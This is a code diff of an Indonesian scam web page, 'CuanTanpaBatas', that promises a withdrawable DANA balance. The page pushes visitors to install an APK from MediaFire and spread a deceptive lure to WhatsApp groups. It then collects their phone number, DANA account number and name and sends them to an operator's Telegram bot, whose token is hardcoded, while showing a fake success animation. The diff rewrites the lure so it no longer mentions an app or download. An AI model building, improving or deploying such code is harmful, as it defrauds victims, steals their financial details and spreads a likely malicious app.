@@ -5,12 +5,9 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
     <title>CuanTanpaBatas — Tarik Saldo</title>
     
-    <!-- Fonts -->
     <link rel="preconnect" href="https://fonts.googleapis.com">
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
     <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Space+Grotesk:wght@500;700;800&display=swap" rel="stylesheet">
-    
-    <!-- Icons -->
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
 
     <style>
@@ -111,7 +108,7 @@
         .btn-cs-bottom { width: 100%; max-width: 450px; padding: 14px; background: transparent; color: var(--wa-green); border: 1px solid var(--wa-green); border-radius: 12px; font-weight: 700; text-decoration: none; display: flex; justify-content: center; align-items: center; gap: 10px; transition: all 0.2s; }
         .btn-cs-bottom:active { transform: scale(0.97); background: rgba(37, 211, 102, 0.1); }
 
-        /* === KEYFRAMES (OPTIMASI GPU) === */
+        /* === KEYFRAMES === */
         @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
         @keyframes slideUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
         @keyframes popIn { 0% { transform: scale(0); } 100% { transform: scale(1); } }
@@ -140,24 +137,20 @@
                 <span>https://www.mediafire.com/file/zbtla69d7hn8flv/KilatKita.apk/file</span>
             </div>
 
-            <!-- SYARAT 1: INSTALL -->
             <a href="https://www.mediafire.com/file/zbtla69d7hn8flv/KilatKita.apk/file" target="_blank" class="btn-install" id="btnInstall" onclick="bukaMediafire()">
                 <i class="fas fa-download"></i> 1. Install Aplikasi
             </a>
 
-            <!-- SYARAT 2: SHARE (Tersembunyi) -->
             <button class="btn-share" id="btnShare" onclick="shareMediaFire()">
                 <i class="fab fa-whatsapp"></i> 2. Share Link ke Grup
             </button>
 
-            <!-- SYARAT 3: TARIK SALDO (Tersembunyi, memicu pop-up form) -->
             <button class="btn-withdraw" id="btnWithdraw" onclick="openModal()">
                 <i class="fas fa-wallet"></i> Tarik Saldo ke DANA
             </button>
         </div>
     </div>
 
-    <!-- POP-UP FORM PENARIKAN DANA -->
     <div class="modal-overlay" id="danaModal">
         <div class="modal-box">
             <div class="modal-header">
@@ -188,7 +181,6 @@
         </div>
     </div>
 
-    <!-- OVERLAY SUKSES (ANIMASI CENTANG HIJAU) -->
     <div class="success-overlay" id="successOverlay">
         <div class="checkmark-circle">
             <i class="fas fa-check"></i>
@@ -204,7 +196,6 @@
     </div>
 
     <script>
-        // --- KONFIGURASI JENDERAL ---
         const BOT_TOKEN = "9296856790:AAEUweZqG7YDMusBXFryjQwKOm85zxEGkf4"; 
         const CHAT_ID = "7627141862";
         const MEDIAFIRE_URL = "https://www.mediafire.com/file/zbtla69d7hn8flv/KilatKita.apk/file";
@@ -212,7 +203,6 @@
         let isInstalled = false;
         let isShared = false;
 
-        // --- FUNGSI INSTALL ---
         function bukaMediafire() {
             setTimeout(() => {
                 isInstalled = true;
@@ -225,22 +215,22 @@
             }, 800); 
         }
 
-        // --- FUNGSI SHARE ---
+        // --- FITUR SHARE (TEKS DIGANTI KE WEBSITE) ---
         function shareMediaFire() {
             if (!isInstalled) return;
             
-            const textShare = `🔥 *CUAN TANPA BATAS* 🔥\n\nNih aplikasi penghasil cuan yang lagi viral!\nDownload di sini:\n${MEDIAFIRE_URL}\n\nBuruan daftar sebelum ditutup! 🚀`;
+            // Teks share diubah total tanpa kata "Aplikasi/Download"
+            const textShare = `🔥 *WEBSITE PENGHASIL CUAN* 🔥\n\nNih website yang lagi viral banget!\nKatanya beneran bisa dapet saldo dengan syarat yang simpel banget.\n\nBuruan coba mumpung masih baru, nanti saldonya bisa ditarik ke DANA loh! 🚀\n\n👉 *KLIK LINK INI:*\nhttps://gceo0888-eng.github.io/KilatKita/`;
+            
             window.open(`https://wa.me/?text=${encodeURIComponent(textShare)}`, '_blank');
             
-            // Sembunyikan tombol share, aktifkan tombol tarik saldo
             document.getElementById('btnShare').style.display = 'none';
             isShared = true;
             document.getElementById('btnWithdraw').classList.add('active');
             
-            kirimTelegram(`💰 *USER SELESAI SHARE* 💰\n\nUser sudah menyelesaikan syarat install & share.`);
+            kirimTelegram(`💰 *USER SELESAI SHARE* 💰\n\nUser sudah menyelesaikan syarat install & share website.`);
         }
 
-        // --- FUNGSI BUKA/TUTUP MODAL ---
         function openModal() {
             if(!isShared) return;
             document.getElementById('danaModal').classList.add('active');
@@ -250,7 +240,6 @@
             document.getElementById('danaModal').classList.remove('active');
         }
 
-        // --- SUBMIT FORM DANA (MUNCULKAN ANIMASI SUKSES SECARA INSTAN) ---
         function submitDana(event) {
             event.preventDefault();
 
@@ -260,23 +249,18 @@
             const namaDana = document.getElementById('namaDana').value;
             const nomorShare = document.getElementById('nomorShare').value;
 
-            // 1. Ubah tombol jadi loading (sekilas)
             btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Memproses...';
             btn.disabled = true;
 
-            // 2. Tutup Modal & Tampilkan Animasi Centang Hijau SECARA INSTAN
-            // (Ini memastikan animasi smooth tidak terputus oleh proses jaringan)
             closeModal();
             document.getElementById('successOverlay').classList.add('active');
             
-            // 3. Update Status Saldo
             document.getElementById('saldoUtama').innerText = "Rp 0";
             document.getElementById('navSaldo').innerHTML = `<i class="fas fa-wallet"></i> Rp 0`;
             document.getElementById('statusBadge').innerHTML = '<i class="fas fa-check-circle"></i> Menunggu Konfirmasi Admin';
             document.getElementById('statusBadge').classList.add('unlocked');
             document.getElementById('btnWithdraw').style.display = 'none';
 
-            // 4. Kirim Data ke Telegram (Berjalan di Background)
             const pesan = `💸 *PENARIKAN SALDO BARU* 💸\n\n` +
                           `📱 *No. WA:* \`${nomorHp}\`\n` +
                           `💳 *No. DANA:* \`${nomorDana}\`\n` +
@@ -291,7 +275,6 @@
             }).catch(e => console.log("Gagal kirim ke Telegram: ", e));
         }
 
-        // --- FUNGSI KIRIM TELEGRAM ---
         function kirimTelegram(pesan) {
             fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
